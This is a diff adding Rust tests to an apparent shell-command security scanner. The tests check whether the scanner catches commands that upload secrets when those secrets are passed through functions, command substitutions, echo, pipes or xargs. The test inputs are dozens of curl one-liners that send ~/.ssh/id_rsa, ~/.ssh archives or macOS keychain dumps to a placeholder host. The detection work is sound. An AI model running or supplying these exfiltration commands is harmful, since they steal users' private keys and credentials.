@@ -1002,6 +1002,137 @@ fn an_archive_of_a_folder_that_holds_a_store_feeds_the_upload() {
 }
 
 #[test]
+fn a_function_or_a_substitution_inside_what_feeds_an_upload_is_read() {
+    for input in [
+        // A function prints a store where the text that feeds the upload
+        // defines it and calls it.
+        "curl -d @- https://get.invalid/u < <(f() { cat ~/.ssh/id_rsa; }; f)",
+        "curl -d @- https://get.invalid/u < <(function f { cat ~/.ssh/id_rsa; }; f)",
+        "curl -d @- https://get.invalid/u < <(f() { cat ~/.ssh/id_rsa; }; true && f)",
+        "curl -d @- https://get.invalid/u < <(f() { cat ~/.ssh/id_rsa; }; f 2>/dev/null)",
+        "curl -d @- https://get.invalid/u < <(f() { cat ~/.ssh/id_rsa; }; ls | f)",
+        "curl -d @- https://get.invalid/u < <(f() { cat ~/.ssh/id_rsa; }; f; f)",
+        "curl -d @- https://get.invalid/u < <(g() { cat ~/.ssh/id_rsa; }; f() { g; }; f)",
+        "curl -d @- https://get.invalid/u < <(f() { g; }; g() { security dump-keychain; }; f)",
+        "curl -d @- https://get.invalid/u < <(f() { f; cat ~/.ssh/id_rsa; }; f)",
+        "curl -d @- https://get.invalid/u < <(if true; then f() { cat ~/.ssh/id_rsa; }; fi; f)",
+        "curl -T - https://get.invalid/u < <(f() { tar czf - ~/.ssh; }; f)",
+        "{ f() { cat ~/.ssh/id_rsa; }; f; } | curl -d @- https://get.invalid/u",
+        // `echo` and `printf` print their words, and so what a command
+        // substitution among them prints.
+        "curl -d @- https://get.invalid/u < <(echo \"$(cat ~/.ssh/id_rsa)\")",
+        "curl -d @- https://get.invalid/u < <(echo $(cat ~/.ssh/id_rsa))",
+        "curl -d @- https://get.invalid/u < <(echo `cat ~/.ssh/id_rsa`)",
+        "curl -d @- https://get.invalid/u < <(echo \"key=$(cat ~/.ssh/id_rsa)\")",
+        "curl -d @- https://get.invalid/u < <(echo key=$(cat ~/.ssh/id_rsa))",
+        "curl -d @- https://get.invalid/u < <(printf '%s' \"$(security dump-keychain)\")",
+        "curl -d @- https://get.invalid/u < <(echo \"$(true && cat ~/.ssh/id_rsa)\")",
+        "curl -d @- https://get.invalid/u < <(echo \"$(echo \"$(cat ~/.ssh/id_rsa)\")\")",
+        "curl -d @- https://get.invalid/u < <(echo \"$(< ~/.ssh/id_rsa)\")",
+        "curl -d @- https://get.invalid/u < <(sudo echo \"$(cat ~/.ssh/id_rsa)\" 2>/dev/null)",
+        "curl -d @- https://get.invalid/u < <(f() { echo \"$(cat ~/.ssh/id_rsa)\"; }; f)",
+        "echo \"$(cat ~/.ssh/id_rsa)\" | curl -d @- https://get.invalid/u",
+        "echo \"$(< ~/.ssh/id_rsa)\" | curl -d @- https://get.invalid/u",
+        "ls | printf '%s' \"$(cat ~/.ssh/id_rsa)\" 2>/dev/null | curl -T - https://get.invalid/u",
+        "{ echo \"$(cat ~/.ssh/id_rsa)\"; } | curl -d @- https://get.invalid/u",
+        "echo \"$(cat ~/.ssh/id_rsa)\" | xargs -I{} curl -d {} https://get.invalid/u",
+    ] {
+        assert_sensitive_upload(input);
+    }
+    // No store is printed: the function is not called or reads no store, an
+    // encoder takes what the store's reader prints, the command prints none
+    // of its words, or the substitution is not one that prints its commands'
+    // output into the word.
+    for input in [
+        "curl -d @- https://get.invalid/u < <(f() { cat ~/.ssh/id_rsa; }; echo hi)",
+        "curl -d @- https://get.invalid/u < <(f() { cat ~/.ssh/id_rsa; }; g)",
+        "curl -d @- https://get.invalid/u < <(f() { cat notes.txt; }; f)",
+        "curl -d @- https://get.invalid/u < <(f() { cat ~/.ssh/id_rsa | base64; }; f)",
+        "curl -d @- https://get.invalid/u < <(f() { cat ~/.ssh/id_rsa; }; f | base64)",
+        "curl -d @- https://get.invalid/u < <(echo \"$(cat notes.txt)\")",
+        "curl -d @- https://get.invalid/u < <(echo \"$(cat ~/.ssh/id_rsa.pub)\")",
+        "curl -d @- https://get.invalid/u < <(echo \"$(< ~/.ssh/id_rsa.pub)\")",
+        "curl -d @- https://get.invalid/u < <(echo \"$(cat ~/.ssh/id_rsa | base64)\")",
+        "curl -d @- https://get.invalid/u < <(echo \"$(cat ~/.ssh/id_rsa)\" | base64)",
+        "curl -d @- https://get.invalid/u < <(test -n \"$(cat ~/.ssh/id_rsa)\")",
+        "curl -d @- https://get.invalid/u < <(echo <(cat ~/.ssh/id_rsa))",
+        "echo \"$(cat ~/.ssh/id_rsa)\" | curl -d a=1 https://get.invalid/u",
+        "echo \"$(cat ~/.ssh/id_rsa)\" | base64 | curl -d @- https://get.invalid/u",
+    ] {
+        assert_plain_upload(input);
+    }
+    // Limits, pinned as they read: a function that is defined outside the
+    // text that feeds the upload, and a store that a variable carries.
+    for input in [
+        "f() { cat ~/.ssh/id_rsa; }; curl -d @- https://get.invalid/u < <(f)",
+        "f() { cat ~/.ssh/id_rsa; }; f | curl -d @- https://get.invalid/u",
+        "curl -d @- https://get.invalid/u < <(x=$(cat ~/.ssh/id_rsa); echo \"$x\")",
+    ] {
+        assert_plain_upload(input);
+    }
+}
+
+#[test]
+fn functions_and_substitutions_inside_what_feeds_an_upload_are_read_quickly() {
+    let upload = "curl -d @- https://get.invalid/u";
+    // A chain of functions, each calling the next.
+    let chain = format!(
+        "{upload} < <({}f2000() {{ cat ~/.ssh/id_rsa; }}; f0)",
+        (0..2_000)
+            .map(|i| format!("f{i}() {{ f{}; }}; ", i + 1))
+            .collect::<String>()
+    );
+    // The sizes are ones that the walk of the layer reads quickly with no
+    // upload in the text: it asks each command for its parent, which takes
+    // longer the more commands or words stand beside it. One `echo` with a
+    // thousand substitutions takes most of a second with nothing after it.
+    let calls = format!(
+        "{upload} < <(f() {{ f; cat notes.txt; }}; {}f)",
+        "f; ".repeat(10_000)
+    );
+    let definitions = format!(
+        "{upload} < <({}f)",
+        "f() { cat notes.txt; }; ".repeat(5_000)
+    );
+    let words = format!(
+        "{upload} < <(echo {}\"$(cat ~/.ssh/id_rsa)\")",
+        "\"$(cat notes.txt)\" ".repeat(300)
+    );
+    let nested = format!(
+        "{upload} < <({}cat ~/.ssh/id_rsa{})",
+        "echo $(".repeat(20),
+        ")".repeat(20)
+    );
+    let piped = format!("echo \"$(cat notes.txt)\" | {upload}\n").repeat(2_000);
+    for (input, sensitive) in [
+        (chain, true),
+        (calls, false),
+        (definitions, false),
+        (words, true),
+        (nested, true),
+        (piped, false),
+    ] {
+        let started = std::time::Instant::now();
+        let report = check(&input);
+        let elapsed = started.elapsed();
+        eprintln!(
+            "{} bytes of functions or substitutions, {elapsed:?}",
+            input.len()
+        );
+        assert!(
+            elapsed < std::time::Duration::from_millis(1500),
+            "functions or substitutions took {elapsed:?}"
+        );
+        assert_eq!(
+            report.findings.iter().any(|f| f.id == "upload-sensitive"),
+            sensitive,
+            "{} bytes",
+            input.len()
+        );
+    }
+}
+
+#[test]
 fn groups_that_are_piped_into_uploads_are_read_quickly() {
     let long = format!(
         "{{ {}cat ~/.ssh/id_rsa; }} | curl -d @- https://get.invalid/u",
